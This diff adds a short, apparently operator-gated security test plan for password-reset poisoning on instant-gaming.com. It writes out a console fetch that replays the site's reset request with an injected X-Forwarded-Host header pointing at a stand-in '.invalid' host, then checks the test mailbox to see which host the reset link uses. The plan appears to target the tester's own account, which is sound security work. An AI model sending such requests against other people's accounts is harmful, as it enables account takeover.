@@ -1,0 +1,11 @@
+# srv-07 — OPERATOR-GATED (reCAPTCHA). Logged-out tab on https://www.instant-gaming.com/en/lost-password/
+### R1
+# 1. Operator enters D's mail.tm address and solves reCAPTCHA but does NOT click submit.
+# 2. In the console, replay the page's own reset request (method/URL/body exactly as ig-igv2-js-en-lostpassword.js builds it,
+#    including the g-recaptcha-response token and usid) as ONE fetch with exactly one extra header:
+#    fetch({{RESET_URL}},{method:'POST',credentials:'include',headers:{'Content-Type':'application/x-www-form-urlencoded; charset=UTF-8','X-Requested-With':'XMLHttpRequest','X-Forwarded-Host':'rst{{N9}}.igqa.invalid'},body:{{PAGE_BUILT_BODY}}})
+# 3. python3 -I tools/mailtm.py read D-commenter -> extract the reset link host only (mask the token).
+# oracle: host == rst{{N9}}.igqa.invalid -> poisoned; host == www.instant-gaming.com -> REFUTED
+
+### cleanup
+# leave D's reset token unused (expires); do not open the link.
